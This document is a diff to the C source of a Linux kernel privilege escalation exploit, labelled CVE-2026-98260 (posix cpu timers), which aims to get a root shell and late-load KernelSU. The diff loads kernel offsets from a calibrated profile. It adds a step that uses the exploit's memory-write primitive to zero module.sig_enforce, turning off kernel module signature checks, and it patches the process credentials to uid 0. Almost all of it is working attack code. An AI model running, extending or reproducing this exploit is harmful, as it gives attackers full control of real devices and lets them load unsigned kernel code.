@@ -3,12 +3,12 @@
 
 /*
  * CVE-2026-98260 - posix cpu timers: uid-0 shell + KernelSU late-load
- * Kernels: timer/kbuilds/ (indexed by timer/kbuilds.h), picked from uname -r
+ * Kernel values: one EK-98260 profile, supplied in EXTRACTKIT_98260_PROFILE.
  * Mitig. : KASLR=on SMEP=on SMAP=on PAN=on; KASAN compiled but disabled
  *
  * The trigger and slab layout are the same; per-build trace call sites, data
- * symbols and BTF offsets live in timer/kbuilds/, and the tracefs event ids
- * are discovered at runtime.
+ * symbols and BTF offsets live in that profile, and the tracefs event ids
+ * are discovered at runtime.  The profile release must equal uname -r.
  *
  * Two endgames:
  *
@@ -54,7 +54,8 @@
 #include <sys/resource.h>
 #include <sys/stat.h>
 
-#include "kbuilds.h"
+#include "profile.h"
+#include "../common/ksyms_lookup.h"
 
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
@@ -72,7 +73,7 @@
 #define TASK_ALLOC_MAX (g_kbuild->task_alloc_max)
 
 /* Per-build values (trace anchors, link-time data symbols, BTF layout, SLUB
- * sizes) live in kbuilds.h and are selected from `uname -r` at startup. */
+ * sizes) come from the calibrated profile at startup. */
 static const struct kbuild *g_kbuild;
 
 #define STATIC_TIMER_SITE (g_kbuild->static_timer_site)
@@ -1860,10 +1861,8 @@ int main(int argc, char **argv)
     g_kbuild = kbuild_current(release, sizeof(release));
     if (!g_kbuild)
     {
-        logf("[-] unsupported kernel: %s\n",
+        logf("[-] no usable EK-98260 profile for running kernel: %s\n",
              release[0] ? release : "(uname failed)");
-        logf("[-] known builds:\n");
-        kbuild_print_supported(stdout);
         return 1;
     }
     if (argc > 1 && !strcmp(argv[1], "build"))
@@ -2012,6 +2011,49 @@ int main(int argc, char **argv)
         if (CRED_UID_OFF == 4 &&
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
             park_forever("fake euid fix failed");
+        /* Clear module.sig_enforce while this process still owns the
+         * one-shot writer and before the uid=0 child execs the finalizer.
+         * Address source: full symbol table or /proc/kallsyms only.  The
+         * rb_erase primitive can only store eight zero bytes, and several
+         * 6.12 tables place init_param_lock.__key at sig_enforce+1.  Never
+         * write forward over those bytes.  End the zero window on the bool
+         * instead: [target-7, target] only clears its low byte.  The seven
+         * preceding bytes are symbol padding on 6.1-style layouts (and on
+         * gd1cdcc28f0f7); on 6.12 layouts they are the upper seven bytes
+         * of idem_lock at target-8, which is zero while the lock is idle.
+         * The parameter readback below is mandatory. */
+        {
+            unsigned long long starget = 0;
+            int sst = -1;
+            int sr = ek_runtime_target("sig_enforce", g_slide, &starget);
+            if (sr != 1) {
+                logf("[*] sigclear: no sig_enforce symbol (lookup=%d)\n", sr);
+                logf("SIGCLEAR=skipped_no_symbol\n");
+            } else if (ek_sig_enforce_state(&sst) != 0) {
+                logf("SIGCLEAR=skipped_absent target=%#llx\n", starget);
+            } else if (sst == 0) {
+                logf("SIGCLEAR=already_zero target=%#llx\n", starget);
+            } else if (ek_sig_enforce_sysfs_try() == 0) {
+                logf("SIGCLEAR=off_sysfs target=%#llx readback=0\n", starget);
+            } else {
+                if (starget < 7) {
+                    logf("SIGCLEAR=failed target=%#llx bad_window\n", starget);
+                    park_forever("sig_enforce bad target");
+                }
+                unsigned long long window = starget - 7;
+                logf("[*] sigclear: self zero target=%#llx window=[%#llx,%#llx]\n",
+                     starget, window, starget);
+                if (stage_write(window, 0, "sig_enforce", raw, NULL))
+                    park_forever("sig_enforce write failed");
+                sst = -1;
+                if (ek_sig_enforce_state(&sst) == 0 && sst == 0)
+                    logf("SIGCLEAR=off_primitive target=%#llx readback=0\n", starget);
+                else {
+                    logf("SIGCLEAR=failed target=%#llx readback=%d\n", starget, sst);
+                    park_forever("sig_enforce readback not zero");
+                }
+            }
+        }
     }
     logf("[+] cred writes landed, waking child\n");
 
